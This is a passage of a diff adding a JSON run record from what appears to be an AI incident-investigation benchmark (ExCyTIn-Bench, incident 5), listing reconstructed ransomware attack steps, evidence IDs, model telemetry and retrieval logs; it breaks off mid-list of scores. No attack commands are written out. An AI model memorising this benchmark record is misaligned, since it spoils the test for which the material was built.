+          ]
+        },
+        {
+          "step_id": "S3",
+          "claim": "Download malicious payload via curl",
+          "status": "supported",
+          "evidence_ids": [
+            "E0028",
+            "E0035"
+          ]
+        },
+        {
+          "step_id": "S4",
+          "claim": "Execute downloaded payload with PowerShell",
+          "status": "weak_single_evidence",
+          "evidence_ids": [
+            "E0035"
+          ]
+        },
+        {
+          "step_id": "S5",
+          "claim": "Delete shadow copies on vnevado-win10r",
+          "status": "weak_single_evidence",
+          "evidence_ids": [
+            "E0031"
+          ]
+        },
+        {
+          "step_id": "S6",
+          "claim": "Tamper recovery settings on vnevado-win10r",
+          "status": "weak_single_evidence",
+          "evidence_ids": [
+            "E0029"
+          ]
+        },
+        {
+          "step_id": "S7",
+          "claim": "Attempt to access Primary Refresh Token on vnevado-win10v",
+          "status": "weak_single_evidence",
+          "evidence_ids": [
+            "E0001"
+          ]
+        },
+        {
+          "step_id": "S8",
+          "claim": "Attempt to access Primary Refresh Token on vnevado-win10s",
+          "status": "weak_single_evidence",
+          "evidence_ids": [
+            "E0037"
+          ]
+        },
+        {
+          "step_id": "S9",
+          "claim": "Attempt to access Primary Refresh Token on vnevado-win10r",
+          "status": "weak_single_evidence",
+          "evidence_ids": [
+            "E0038"
+          ]
+        },
+        {
+          "step_id": "S10",
+          "claim": "Malware detected during lateral movement on vnevado-win10r",
+          "status": "weak_single_evidence",
+          "evidence_ids": [
+            "E0039"
+          ]
+        },
+        {
+          "step_id": "S11",
+          "claim": "Ransomware payload remotely launched on vnevado-win11t",
+          "status": "weak_single_evidence",
+          "evidence_ids": [
+            "E0017"
+          ]
+        },
+        {
+          "step_id": "S12",
+          "claim": "Ransomware payload remotely launched on vnevado-win11u",
+          "status": "weak_single_evidence",
+          "evidence_ids": [
+            "E0023"
+          ]
+        },
+        {
+          "step_id": "S13",
+          "claim": "Delete shadow copies on vnevado-win11t",
+          "status": "supported",
+          "evidence_ids": [
+            "E0054",
+            "E0065"
+          ]
+        },
+        {
+          "step_id": "S14",
+          "claim": "Tamper recovery settings on vnevado-win11t",
+          "status": "weak_single_evidence",
+          "evidence_ids": [
+            "E0016"
+          ]
+        },
+        {
+          "step_id": "S15",
+          "claim": "Command and Control traffic blocked on vnevado-win11t",
+          "status": "weak_single_evidence",
+          "evidence_ids": [
+            "E0051"
+          ]
+        }
+      ],
+      "open_questions": [
+        "Look for corroborating evidence for S2: Lateral movement via PsExec",
+        "Look for corroborating evidence for S4: Execute downloaded payload with PowerShell",
+        "Look for corroborating evidence for S5: Delete shadow copies on vnevado-win10r",
+        "Look for corroborating evidence for S6: Tamper recovery settings on vnevado-win10r",
+        "Look for corroborating evidence for S7: Attempt to access Primary Refresh Token on vnevado-win10v",
+        "Look for corroborating evidence for S8: Attempt to access Primary Refresh Token on vnevado-win10s",
+        "Look for corroborating evidence for S9: Attempt to access Primary Refresh Token on vnevado-win10r",
+        "Look for corroborating evidence for S10: Malware detected during lateral movement on vnevado-win10r",
+        "Look for corroborating evidence for S11: Ransomware payload remotely launched on vnevado-win11t",
+        "Look for corroborating evidence for S12: Ransomware payload remotely launched on vnevado-win11u",
+        "Look for corroborating evidence for S14: Tamper recovery settings on vnevado-win11t",
+        "Look for corroborating evidence for S15: Command and Control traffic blocked on vnevado-win11t"
+      ]
+    },
+    "grounding_check": true,
+    "grounding_check_note": {
+      "enabled": true,
+      "observed_evidence_count": 68,
+      "removed_step_ids": [],
+      "removed_step_count": 0,
+      "removed_edge_count": 0,
+      "filtered_evidence_count": 0
+    },
+    "retrieval_kernel": "ECRAG",
+    "planner": "llm",
+    "provider": "openai",
+    "model": "gpt-oss-120b",
+    "temperature": 0.0,
+    "num_predict": null,
+    "max_tokens": null,
+    "num_ctx": null,
+    "thinking": null,
+    "reasoning_effort": null,
+    "response_format": null,
+    "system_wrapper": null,
+    "system_wrapper_present": null,
+    "model_digest": null,
+    "model_quant": null,
+    "prompt_token": null,
+    "output_token": null,
+    "prompt_tokens_total": null,
+    "output_tokens_total": null,
+    "total_tokens_total": null,
+    "prompt_tokens_max": null,
+    "output_tokens_max": null,
+    "prompt_tokens_last": null,
+    "output_tokens_last": null,
+    "finish_reason": null,
+    "finish_reasons": [],
+    "model_call_telemetry": [
+      {
+        "prompt_chars": 30058,
+        "output_chars": 4524
+      },
+      {
+        "prompt_chars": 37530,
+        "output_chars": 2451
+      },
+      {
+        "prompt_chars": 41737,
+        "output_chars": 2656
+      },
+      {
+        "prompt_chars": 3496,
+        "output_chars": 1011
+      },
+      {
+        "prompt_chars": 45821,
+        "output_chars": 2269
+      },
+      {
+        "prompt_chars": 48397,
+        "output_chars": 2899
+      },
+      {
+        "prompt_chars": 51938,
+        "output_chars": 11460
+      },
+      {
+        "prompt_chars": 63832,
+        "output_chars": 16592
+      },
+      {
+        "prompt_chars": 74752,
+        "output_chars": 15807
+      },
+      {
+        "prompt_chars": 77902,
+        "output_chars": 18839
+      },
+      {
+        "prompt_chars": 89264,
+        "output_chars": 20399
+      },
+      {
+        "prompt_chars": 107188,
+        "output_chars": 23570
+      },
+      {
+        "prompt_chars": 93833,
+        "output_chars": 23199
+      },
+      {
+        "prompt_chars": 93932,
+        "output_chars": 21941
+      },
+      {
+        "prompt_chars": 111717,
+        "output_chars": 20614
+      },
+      {
+        "prompt_chars": 111504,
+        "output_chars": 23448
+      },
+      {
+        "prompt_chars": 12878,
+        "output_chars": 19707
+      },
+      {
+        "prompt_chars": 82120,
+        "output_chars": 18716
+      }
+    ],
+    "max_turns": 15,
+    "turns_used": 15,
+    "actual_turn_count": 15,
+    "turn_event_count": 15,
+    "query_count": 11,
+    "observed_evidence_count": 68,
+    "action_type_counts": {
+      "inspect_evidence": 8,
+      "checkpoint_submit": 2,
+      "observe": 1,
+      "expand_entity": 2,
+      "query_evidence": 1,
+      "submit": 1
+    },
+    "model_call_count": 18,
+    "model_call_phase_counts": {
+      "controller": 15,
+      "json_repair": 2,
+      "reflection": 1
+    },
+    "controller_call_count": 15,
+    "json_repair_call_count": 2,
+    "json_repair_success_count": 2,
+    "json_repair_event_count": 2,
+    "json_repair_attempts": 2,
+    "json_repair_success": true,
+    "json_salvage_count": 0,
+    "json_repair_events": [
+      {
+        "turn": 3,
+        "repair_attempt": 1,
+        "input_error": "Expecting property name enclosed in double quotes: line 5 column 2 (char 191)",
+        "success": true
+      },
+      {
+        "turn": 15,
+        "repair_attempt": 1,
+        "input_error": "Expecting property name enclosed in double quotes: line 5 column 21 (char 206)",
+        "success": true
+      }
+    ],
+    "reflection_call_count": 1,
+    "synthesis_call_count": 0,
+    "forced_synthesis_call_count": 0,
+    "synthesis_fallback_count": 0,
+    "synthesis_success": false,
+    "synthesis_success_count": 0,
+    "synthesis_events": [],
+    "termination_reason": "submit",
+    "give_up": false,
+    "early_stop_triggered": false,
+    "early_stop_count": 0,
+    "no_new_evidence_stop_count": 0,
+    "no_new_evidence_patience": 3,
+    "no_new_evidence_streak": 0,
+    "support_gate_attempt_count": 0,
+    "support_gate_block_count": 0,
+    "support_gate_repair_count": 0,
+    "support_gate_unresolved_count": 0,
+    "support_gate_repair_queries": [],
+    "support_gate_events": [],
+    "top_k_per_query": 32,
+    "unobserved_explicit_id_request_count": 0,
+    "blocked_unobserved_explicit_id_count": 0,
+    "empty_result_fallback_count": 0,
+    "empty_result_fallback_success_count": 0,
+    "stream": {
+      "enabled": true,
+      "window_size": 6,
+      "windows_total": 12,
+      "windows_delivered": 12,
+      "cards_total": 68,
+      "cards_arrived": 68,
+      "coverage_at_submit": 1.0,
+      "stream_exhausted": true,
+      "order_source": "precomputed",
+      "source_offsets_sec": {
+        "external_sources/SecRL/secgym/qagen/graph_files/incident_5.graphml#node=36": 0.0,
+        "external_sources/SecRL/secgym/qagen/graph_files/incident_5.graphml#node=151": 0.0,
+        "external_sources/SecRL/secgym/qagen/graph_files/incident_5.graphml#node=55": 0.0,
+        "external_sources/SecRL/secgym/qagen/graph_files/incident_5.graphml#node=110": 0.0,
+        "external_sources/SecRL/secgym/qagen/graph_files/incident_5.graphml#node=150": 0.0,
+        "external_sources/SecRL/secgym/qagen/graph_files/incident_5.graphml#node=91": 0.0,
+        "external_sources/SecRL/secgym/qagen/graph_files/incident_5.graphml#node=15": 0.0,
+        "external_sources/SecRL/secgym/qagen/graph_files/incident_5.graphml#node=156": 0.0,
+        "external_sources/SecRL/secgym/qagen/graph_files/incident_5.graphml#node=122": 0.0,
+        "external_sources/SecRL/secgym/qagen/graph_files/incident_5.graphml#node=161": 0.0,
+        "external_sources/SecRL/secgym/qagen/graph_files/incident_5.graphml#node=130": 0.0,
+        "external_sources/SecRL/secgym/qagen/graph_files/incident_5.graphml#node=115": 0.0,
+        "external_sources/SecRL/secgym/qagen/graph_files/incident_5.graphml#node=129": 0.0,
+        "external_sources/SecRL/secgym/qagen/graph_files/incident_5.graphml#node=131": 0.0,
+        "external_sources/SecRL/secgym/qagen/graph_files/incident_5.graphml#node=174": 0.0,
+        "external_sources/SecRL/secgym/qagen/graph_files/incident_5.graphml#node=84": 0.0,
+        "external_sources/SecRL/secgym/qagen/graph_files/incident_5.graphml#node=134": 0.0,
+        "external_sources/SecRL/secgym/qagen/graph_files/incident_5.graphml#node=138": 0.0,
+        "external_sources/SecRL/secgym/qagen/graph_files/incident_5.graphml#node=143": 0.0,
+        "external_sources/SecRL/secgym/qagen/graph_files/incident_5.graphml#node=157": 0.0,
+        "external_sources/SecRL/secgym/qagen/graph_files/incident_5.graphml#node=93": 0.0,
+        "external_sources/SecRL/secgym/qagen/graph_files/incident_5.graphml#node=100": 0.0,
+        "external_sources/SecRL/secgym/qagen/graph_files/incident_5.graphml#node=139": 0.0,
+        "external_sources/SecRL/secgym/qagen/graph_files/incident_5.graphml#node=147": 0.0,
+        "external_sources/SecRL/secgym/qagen/graph_files/incident_5.graphml#node=140": 0.0,
+        "external_sources/SecRL/secgym/qagen/graph_files/incident_5.graphml#node=57": 0.0,
+        "external_sources/SecRL/secgym/qagen/graph_files/incident_5.graphml#node=96": 0.0,
+        "external_sources/SecRL/secgym/qagen/graph_files/incident_5.graphml#node=144": 0.0,
+        "external_sources/SecRL/secgym/qagen/graph_files/incident_5.graphml#node=120": 0.0,
+        "external_sources/SecRL/secgym/qagen/graph_files/incident_5.graphml#node=155": 0.0,
+        "external_sources/SecRL/secgym/qagen/graph_files/incident_5.graphml#node=70": 0.0,
+        "external_sources/SecRL/secgym/qagen/graph_files/incident_5.graphml#node=136": 0.0,
+        "external_sources/SecRL/secgym/qagen/graph_files/incident_5.graphml#node=9": 0.0,
+        "external_sources/SecRL/secgym/qagen/graph_files/incident_5.graphml#node=135": 0.0,
+        "external_sources/SecRL/secgym/qagen/graph_files/incident_5.graphml#node=98": 0.0,
+        "external_sources/SecRL/secgym/qagen/graph_files/incident_5.graphml#node=106": 0.0,
+        "external_sources/SecRL/secgym/qagen/graph_files/incident_5.graphml#node=113": 0.0,
+        "external_sources/SecRL/secgym/qagen/graph_files/incident_5.graphml#node=71": 0.0,
+        "external_sources/SecRL/secgym/qagen/graph_files/incident_5.graphml#node=158": 0.0,
+        "external_sources/SecRL/secgym/qagen/graph_files/incident_5.graphml#node=137": 0.0,
+        "external_sources/SecRL/secgym/qagen/graph_files/incident_5.graphml#node=103": 0.0,
+        "external_sources/SecRL/secgym/qagen/graph_files/incident_5.graphml#node=101": 0.0,
+        "external_sources/SecRL/secgym/qagen/graph_files/incident_5.graphml#node=107": 0.0,
+        "external_sources/SecRL/secgym/qagen/graph_files/incident_5.graphml#node=79": 0.0,
+        "external_sources/SecRL/secgym/qagen/graph_files/incident_5.graphml#node=145": 0.0,
+        "external_sources/SecRL/secgym/qagen/graph_files/incident_5.graphml#node=75": 0.0,
+        "external_sources/SecRL/secgym/qagen/graph_files/incident_5.graphml#node=116": 0.0,
+        "external_sources/SecRL/secgym/qagen/graph_files/incident_5.graphml#node=159": 0.0,
+        "external_sources/SecRL/secgym/qagen/graph_files/incident_5.graphml#node=82": 0.0,
+        "external_sources/SecRL/secgym/qagen/graph_files/incident_5.graphml#node=127": 0.0,
+        "external_sources/SecRL/secgym/qagen/graph_files/incident_5.graphml#node=149": 0.0,
+        "external_sources/SecRL/secgym/qagen/graph_files/incident_5.graphml#node=66": 0.0,
+        "external_sources/SecRL/secgym/qagen/graph_files/incident_5.graphml#node=146": 0.0,
+        "external_sources/SecRL/secgym/qagen/graph_files/incident_5.graphml#node=41": 0.0,
+        "external_sources/SecRL/secgym/qagen/graph_files/incident_5.graphml#node=88": 0.0,
+        "external_sources/SecRL/secgym/qagen/graph_files/incident_5.graphml#node=76": 0.0,
+        "external_sources/SecRL/secgym/qagen/graph_files/incident_5.graphml#node=117": 0.0,
+        "external_sources/SecRL/secgym/qagen/graph_files/incident_5.graphml#node=112": 0.0,
+        "external_sources/SecRL/secgym/qagen/graph_files/incident_5.graphml#node=121": 0.0,
+        "external_sources/SecRL/secgym/qagen/graph_files/incident_5.graphml#node=0": 0.0,
+        "external_sources/SecRL/secgym/qagen/graph_files/incident_5.graphml#node=118": 0.0,
+        "external_sources/SecRL/secgym/qagen/graph_files/incident_5.graphml#node=128": 0.0,
+        "external_sources/SecRL/secgym/qagen/graph_files/incident_5.graphml#node=73": 0.0,
+        "external_sources/SecRL/secgym/qagen/graph_files/incident_5.graphml#node=14": 0.0,
+        "external_sources/SecRL/secgym/qagen/graph_files/incident_5.graphml#node=160": 0.0,
+        "external_sources/SecRL/secgym/qagen/graph_files/incident_5.graphml#node=105": 0.0,
+        "external_sources/SecRL/secgym/qagen/graph_files/incident_5.graphml#node=148": 0.0,
+        "external_sources/SecRL/secgym/qagen/graph_files/incident_5.graphml#node=171": 0.0
+      },
+      "stream_windows_config": 12,
+      "stream_window_cap": 32,
+      "schedule": "uniform",
+      "visibility": "push",
+      "window_sizes": [
+        6,
+        6,
+        6,
+        6,
+        6,
+        6,
+        6,
+        6,
+        6,
+        6,
+        6,
+        2
+      ],
+      "stream_phases": "3,4,7",
+      "stream_phase_weights": "1,2,3"
+    },
+    "prompt_profile": "visible_anchor",
+    "benchmark_case_id": "excytin-incident-5.alert-only",
+    "incident_id": "excytin-incident-5.alert-only",
+    "dataset": "excytin",
+    "source_dataset": "ExCyTIn-Bench/SecRL",
+    "source_incident_id": "incident_5",
+    "native_profile": "alert-only",
+    "noise_tier": "clean",
+    "length_bucket": "L",
+    "length_bucket_label": "long",
+    "step_unit": "alert-node",
+    "retrieval_note": {
+      "mode": "agentic_observed_evidence",
+      "retrieval_kernel": "ECRAG",
+      "selected_evidence_ids": [
+        "E0001",
+        "E0002",
+        "E0003",
+        "E0004",
+        "E0005",
+        "E0006",
+        "E0007",
+        "E0008",
+        "E0009",
+        "E0010",
+        "E0011",
+        "E0012",
+        "E0013",
+        "E0014",
+        "E0015",
+        "E0016",
+        "E0017",
+        "E0018",
+        "E0019",
+        "E0020",
+        "E0021",
+        "E0022",
+        "E0023",
+        "E0024",
+        "E0025",
+        "E0026",
+        "E0027",
+        "E0028",
+        "E0029",
+        "E0030",
+        "E0031",
+        "E0032",
+        "E0033",
+        "E0034",
+        "E0035",
+        "E0036",
+        "E0037",
+        "E0038",
+        "E0039",
+        "E0040",
+        "E0041",
+        "E0042",
+        "E0043",
+        "E0044",
+        "E0045",
+        "E0046",
+        "E0047",
+        "E0048",
+        "E0049",
+        "E0050",
+        "E0051",
+        "E0052",
+        "E0053",
+        "E0054",
+        "E0055",
+        "E0056",
+        "E0057",
+        "E0058",
+        "E0059",
+        "E0060",
+        "E0061",
+        "E0062",
+        "E0063",
+        "E0064",
+        "E0065",
+        "E0066",
+        "E0067",
+        "E0068"
+      ],
+      "n_selected": 68,
+      "per_turn": [
+        {
+          "kernel": "STREAM",
+          "mode": "stream_window",
+          "action_type": "stream_window",
+          "window_index": 1,
+          "window_size": 6,
+          "new_evidence_ids": [
+            "E0001",
+            "E0002",
+            "E0003",
+            "E0004",
+            "E0005",
+            "E0006"
+          ],
+          "arrived_total": 6,
+          "stream_exhausted": false,
+          "selected_evidence_ids": [
+            "E0001",
+            "E0002",
+            "E0003",
+            "E0004",
+            "E0005",
+            "E0006"
+          ]
+        },
+        {
+          "kernel": "ECRAG",
+          "mode": "typed_inspect_evidence_full_cards",
+          "action_type": "inspect_evidence",
+          "selected_evidence_ids": [
+            "E0006"
+          ],
+          "no_hidden_fields_available": true,
+          "explicit_evidence_ids": [
+            "E0006"
+          ],
+          "allowed_explicit_evidence_ids": [
+            "E0006"
+          ],
+          "blocked_unobserved_explicit_evidence_ids": [],
+          "unobserved_explicit_id_request_count": 0,
+          "blocked_unobserved_explicit_id_count": 0,
+          "explicit_id_policy": "explicit evidence IDs must already be observed before typed tools can inspect or pivot from them",
+          "original_query_intent": "E0006",
+          "cleaned_query_intent": "E0006"
+        },
+        {
+          "kernel": "STREAM",
+          "mode": "stream_window",
+          "action_type": "stream_window",
+          "window_index": 2,
+          "window_size": 6,
+          "new_evidence_ids": [
+            "E0007",
+            "E0008",
+            "E0009",
+            "E0010",
+            "E0011",
+            "E0012"
+          ],
+          "arrived_total": 12,
+          "stream_exhausted": false,
+          "selected_evidence_ids": [
+            "E0007",
+            "E0008",
+            "E0009",
+            "E0010",
+            "E0011",
+            "E0012"
+          ]
+        },
+        {
+          "kernel": "ECRAG",
+          "mode": "typed_inspect_evidence_full_cards",
+          "action_type": "inspect_evidence",
+          "selected_evidence_ids": [
+            "E0008"
+          ],
+          "no_hidden_fields_available": true,
+          "explicit_evidence_ids": [
+            "E0008"
+          ],
+          "allowed_explicit_evidence_ids": [
+            "E0008"
+          ],
+          "blocked_unobserved_explicit_evidence_ids": [],
+          "unobserved_explicit_id_request_count": 0,
+          "blocked_unobserved_explicit_id_count": 0,
+          "explicit_id_policy": "explicit evidence IDs must already be observed before typed tools can inspect or pivot from them",
+          "original_query_intent": "inspect_evidence E0008",
+          "cleaned_query_intent": "E0008"
+        },
+        {
+          "kernel": "STREAM",
+          "mode": "stream_window",
+          "action_type": "stream_window",
+          "window_index": 3,
+          "window_size": 6,
+          "new_evidence_ids": [
+            "E0013",
+            "E0014",
+            "E0015",
+            "E0016",
+            "E0017",
+            "E0018"
+          ],
+          "arrived_total": 18,
+          "stream_exhausted": false,
+          "selected_evidence_ids": [
+            "E0013",
+            "E0014",
+            "E0015",
+            "E0016",
+            "E0017",
+            "E0018"
+          ]
+        },
+        {
+          "kernel": "ECRAG",
+          "mode": "typed_inspect_evidence_full_cards",
+          "action_type": "inspect_evidence",
+          "selected_evidence_ids": [
+            "E0012"
+          ],
+          "no_hidden_fields_available": true,
+          "explicit_evidence_ids": [
+            "E0012"
+          ],
+          "allowed_explicit_evidence_ids": [
+            "E0012"
+          ],
+          "blocked_unobserved_explicit_evidence_ids": [],
+          "unobserved_explicit_id_request_count": 0,
+          "blocked_unobserved_explicit_id_count": 0,
+          "explicit_id_policy": "explicit evidence IDs must already be observed before typed tools can inspect or pivot from them",
+          "original_query_intent": "E0012",
+          "cleaned_query_intent": "E0012"
+        },
+        {
+          "kernel": "STREAM",
+          "mode": "stream_window",
+          "action_type": "stream_window",
+          "window_index": 4,
+          "window_size": 6,
+          "new_evidence_ids": [
+            "E0019",
+            "E0020",
+            "E0021",
+            "E0022",
+            "E0023",
+            "E0024"
+          ],
+          "arrived_total": 24,
+          "stream_exhausted": false,
+          "selected_evidence_ids": [
+            "E0019",
+            "E0020",
+            "E0021",
+            "E0022",
+            "E0023",
+            "E0024"
+          ]
+        },
+        {
+          "kernel": "ECRAG",
+          "mode": "typed_inspect_evidence_full_cards",
+          "action_type": "inspect_evidence",
+          "selected_evidence_ids": [
+            "E0015"
+          ],
+          "no_hidden_fields_available": true,
+          "explicit_evidence_ids": [
+            "E0015"
+          ],
+          "allowed_explicit_evidence_ids": [
+            "E0015"
+          ],
+          "blocked_unobserved_explicit_evidence_ids": [],
+          "unobserved_explicit_id_request_count": 0,
+          "blocked_unobserved_explicit_id_count": 0,
+          "explicit_id_policy": "explicit evidence IDs must already be observed before typed tools can inspect or pivot from them",
+          "original_query_intent": "E0015",
+          "cleaned_query_intent": "E0015"
+        },
+        {
+          "kernel": "STREAM",
+          "mode": "stream_window",
+          "action_type": "stream_window",
+          "window_index": 5,
+          "window_size": 6,
+          "new_evidence_ids": [
+            "E0025",
+            "E0026",
+            "E0027",
+            "E0028",
+            "E0029",
+            "E0030"
+          ],
+          "arrived_total": 30,
+          "stream_exhausted": false,
+          "selected_evidence_ids": [
+            "E0025",
+            "E0026",
+            "E0027",
+            "E0028",
+            "E0029",
+            "E0030"
+          ]
+        },
+        {
+          "kernel": "ECRAG",
+          "mode": "typed_inspect_evidence_full_cards",
+          "action_type": "inspect_evidence",
+          "selected_evidence_ids": [
+            "E0017"
+          ],
+          "no_hidden_fields_available": true,
+          "explicit_evidence_ids": [
+            "E0017"
+          ],
+          "allowed_explicit_evidence_ids": [
+            "E0017"
+          ],
+          "blocked_unobserved_explicit_evidence_ids": [],
+          "unobserved_explicit_id_request_count": 0,
+          "blocked_unobserved_explicit_id_count": 0,
+          "explicit_id_policy": "explicit evidence IDs must already be observed before typed tools can inspect or pivot from them",
+          "original_query_intent": "inspect_evidence E0017",
+          "cleaned_query_intent": "E0017"
+        },
+        {
+          "kernel": "STREAM",
+          "mode": "stream_window",
+          "action_type": "stream_window",
+          "window_index": 6,
+          "window_size": 6,
+          "new_evidence_ids": [
+            "E0031",
+            "E0032",
+            "E0033",
+            "E0034",
+            "E0035",
+            "E0036"
+          ],
+          "arrived_total": 36,
+          "stream_exhausted": false,
+          "selected_evidence_ids": [
+            "E0031",
+            "E0032",
+            "E0033",
+            "E0034",
+            "E0035",
+            "E0036"
+          ]
+        },
+        {
+          "kernel": "STREAM",
+          "mode": "stream_window",
+          "action_type": "stream_window",
+          "window_index": 7,
+          "window_size": 6,
+          "new_evidence_ids": [
+            "E0037",
+            "E0038",
+            "E0039",
+            "E0040",
+            "E0041",
+            "E0042"
+          ],
+          "arrived_total": 42,
+          "stream_exhausted": false,
+          "selected_evidence_ids": [
+            "E0037",
+            "E0038",
+            "E0039",
+            "E0040",
+            "E0041",
+            "E0042"
+          ]
+        },
+        {
+          "kernel": "STREAM",
+          "mode": "stream_window",
+          "action_type": "stream_window",
+          "window_index": 8,
+          "window_size": 6,
+          "new_evidence_ids": [
+            "E0043",
+            "E0044",
+            "E0045",
+            "E0046",
+            "E0047",
+            "E0048"
+          ],
+          "arrived_total": 48,
+          "stream_exhausted": false,
+          "selected_evidence_ids": [
+            "E0043",
+            "E0044",
+            "E0045",
+            "E0046",
+            "E0047",
+            "E0048"
+          ]
+        },
+        {
+          "kernel": "ECRAG",
+          "mode": "typed_inspect_evidence_full_cards",
+          "action_type": "inspect_evidence",
+          "selected_evidence_ids": [
+            "E0043"
+          ],
+          "no_hidden_fields_available": true,
+          "explicit_evidence_ids": [
+            "E0043"
+          ],
+          "allowed_explicit_evidence_ids": [
+            "E0043"
+          ],
+          "blocked_unobserved_explicit_evidence_ids": [],
+          "unobserved_explicit_id_request_count": 0,
+          "blocked_unobserved_explicit_id_count": 0,
+          "explicit_id_policy": "explicit evidence IDs must already be observed before typed tools can inspect or pivot from them",
+          "original_query_intent": "E0043",
+          "cleaned_query_intent": "E0043"
+        },
+        {
+          "kernel": "STREAM",
+          "mode": "stream_window",
+          "action_type": "stream_window",
+          "window_index": 9,
+          "window_size": 6,
+          "new_evidence_ids": [
+            "E0049",
+            "E0050",
+            "E0051",
+            "E0052",
+            "E0053",
+            "E0054"
+          ],
+          "arrived_total": 54,
+          "stream_exhausted": false,
+          "selected_evidence_ids": [
+            "E0049",
+            "E0050",
+            "E0051",
+            "E0052",
+            "E0053",
+            "E0054"
+          ]
+        },
+        {
+          "kernel": "ECRAG",
+          "mode": "typed_inspect_evidence_full_cards",
+          "action_type": "inspect_evidence",
+          "selected_evidence_ids": [
+            "E0049"
+          ],
+          "no_hidden_fields_available": true,
+          "explicit_evidence_ids": [
+            "E0049"
+          ],
+          "allowed_explicit_evidence_ids": [
+            "E0049"
+          ],
+          "blocked_unobserved_explicit_evidence_ids": [],
+          "unobserved_explicit_id_request_count": 0,
+          "blocked_unobserved_explicit_id_count": 0,
+          "explicit_id_policy": "explicit evidence IDs must already be observed before typed tools can inspect or pivot from them",
+          "original_query_intent": "E0049",
+          "cleaned_query_intent": "E0049"
+        },
+        {
+          "kernel": "STREAM",
+          "mode": "stream_window",
+          "action_type": "stream_window",
+          "window_index": 10,
+          "window_size": 6,
+          "new_evidence_ids": [
+            "E0055",
+            "E0056",
+            "E0057",
+            "E0058",
+            "E0059",
+            "E0060"
+          ],
+          "arrived_total": 60,
+          "stream_exhausted": false,
+          "selected_evidence_ids": [
+            "E0055",
+            "E0056",
+            "E0057",
+            "E0058",
+            "E0059",
+            "E0060"
+          ]
+        },
+        {
+          "kernel": "ECRAG",
+          "mode": "typed_expand_entity_graph_neighborhood",
+          "action_type": "expand_entity",
+          "merged_from_inspect_evidence": false,
+          "seed_evidence_ids": [
+            "E0001",
+            "E0002",
+            "E0003",
+            "E0004",
+            "E0005",
+            "E0006",
+            "E0007",
+            "E0008",
+            "E0009",
+            "E0010",
+            "E0011",
+            "E0012",
+            "E0013",
+            "E0014",
+            "E0015",
+            "E0016",
+            "E0017",
+            "E0018",
+            "E0019",
+            "E0020",
+            "E0021",
+            "E0022",
+            "E0023",
+            "E0024",
+            "E0025",
+            "E0026",
+            "E0028",
+            "E0030",
+            "E0031",
+            "E0033",
+            "E0035",
+            "E0036",
+            "E0039",
+            "E0040",
+            "E0042",
+            "E0043",
+            "E0045",
+            "E0047",
+            "E0048",
+            "E0050",
+            "E0051",
+            "E0052",
+            "E0053",
+            "E0054",
+            "E0055",
+            "E0056",
+            "E0057",
+            "E0058",
+            "E0059",
+            "E0060"
+          ],
+          "pivot_entities": [
+            "//vectorsandarrows.com",
+            "/all",
+            "99.83.111.100",
+            "user",
+            "/set",
+            "107.224.99.179",
+            "//secur",
+            "//security.microsoft.com/threatanalytics3/05658b6c-dc62-496d-ad3c-c6a795a33c27/analystreport",
+            "//security.microsoft.com/threatanalytics3/c6674205-df28-453a-9e42-0010b7979bdd/overview",
+            "//vnevado-jumpv"
+          ],
+          "selected_evidence_ids": [
+            "E0022",
+            "E0036",
+            "E0004",
+            "E0012",
+            "E0009",
+            "E0013",
+            "E0011",
+            "E0014",
+            "E0017",
+            "E0018",
+            "E0023",
+            "E0025",
+            "E0019",
+            "E0028",
+            "E0024",
+            "E0007",
+            "E0005",
+            "E0002",
+            "E0030",
+            "E0008",
+            "E0020",
+            "E0010",
+            "E0015",
+            "E0001",
+            "E0003",
+            "E0026",
+            "E0031",
+            "E0016",
+            "E0033",
+            "E0006",
+            "E0021",
+            "E0035"
+          ],
+          "explicit_evidence_ids": [],
+          "allowed_explicit_evidence_ids": [],
+          "blocked_unobserved_explicit_evidence_ids": [],
+          "unobserved_explicit_id_request_count": 0,
+          "blocked_unobserved_explicit_id_count": 0,
+          "explicit_id_policy": "explicit evidence IDs must already be observed before typed tools can inspect or pivot from them",
+          "original_query_intent": "vnevado-win11u.vnevado.alpineskihouse.co",
+          "cleaned_query_intent": "vnevado-win11u.vnevado.alpineskihouse.co"
+        },
+        {
+          "kernel": "STREAM",
+          "mode": "stream_window",
+          "action_type": "stream_window",
+          "window_index": 11,
+          "window_size": 6,
+          "new_evidence_ids": [
+            "E0061",
+            "E0062",
+            "E0063",
+            "E0064",
+            "E0065",
+            "E0066"
+          ],
+          "arrived_total": 66,
+          "stream_exhausted": false,
+          "selected_evidence_ids": [
+            "E0061",
+            "E0062",
+            "E0063",
+            "E0064",
+            "E0065",
+            "E0066"
+          ]
+        },
+        {
+          "kernel": "STREAM",
+          "mode": "stream_window",
+          "action_type": "stream_window",
+          "window_index": 12,
+          "window_size": 2,
+          "new_evidence_ids": [
+            "E0067",
+            "E0068"
+          ],
+          "arrived_total": 68,
+          "stream_exhausted": true,
+          "selected_evidence_ids": [
+            "E0067",
+            "E0068"
+          ]
+        },
+        {
+          "kernel": "ECRAG",
+          "mode": "typed_inspect_evidence_full_cards",
+          "action_type": "inspect_evidence",
+          "selected_evidence_ids": [
+            "E0067",
+            "E0068"
+          ],
+          "no_hidden_fields_available": true,
+          "explicit_evidence_ids": [
+            "E0067",
+            "E0068"
+          ],
+          "allowed_explicit_evidence_ids": [
+            "E0067",
+            "E0068"
+          ],
+          "blocked_unobserved_explicit_evidence_ids": [],
+          "unobserved_explicit_id_request_count": 0,
+          "blocked_unobserved_explicit_id_count": 0,
+          "explicit_id_policy": "explicit evidence IDs must already be observed before typed tools can inspect or pivot from them",
+          "original_query_intent": "inspect_evidence E0067, E0068",
+          "cleaned_query_intent": "E0067, E0068"
+        },
+        {
+          "kernel": "ECRAG",
+          "mode": "step_query_evidence_centric_expand_rerank",
+          "selected_evidence_ids": [
+            "E0022",
+            "E0042",
+            "E0041",
+            "E0036",
+            "E0043",
+            "E0004",
+            "E0037",
+            "E0047",
+            "E0057",
+            "E0061",
+            "E0029",
+            "E0059",
+            "E0009",
+            "E0018",
+            "E0025",
+            "E0028",
+            "E0045",
+            "E0024",
+            "E0051",
+            "E0030",
+            "E0020",
+            "E0065",
+            "E0001",
+            "E0026",
+            "E0031",
+            "E0038",
+            "E0063",
+            "E0056",
+            "E0044",
+            "E0049",
+            "E0055",
+            "E0033"
+          ],
+          "scores": [
+            {
+              "evidence_id": "E0049",
+              "score": 3.6752
+            },
+            {
+              "evidence_id": "E0061",
+              "score": 3.6742
+            },
+            {
+              "evidence_id": "E0037",
+              "score": 3.6716
+            },
+            {
+              "evidence_id": "E0038",
+              "score": 3.6704
+            },
+            {
+              "evidence_id": "E0001",
+              "score": 3.6582
+            },
+            {
+              "evidence_id": "E0033",
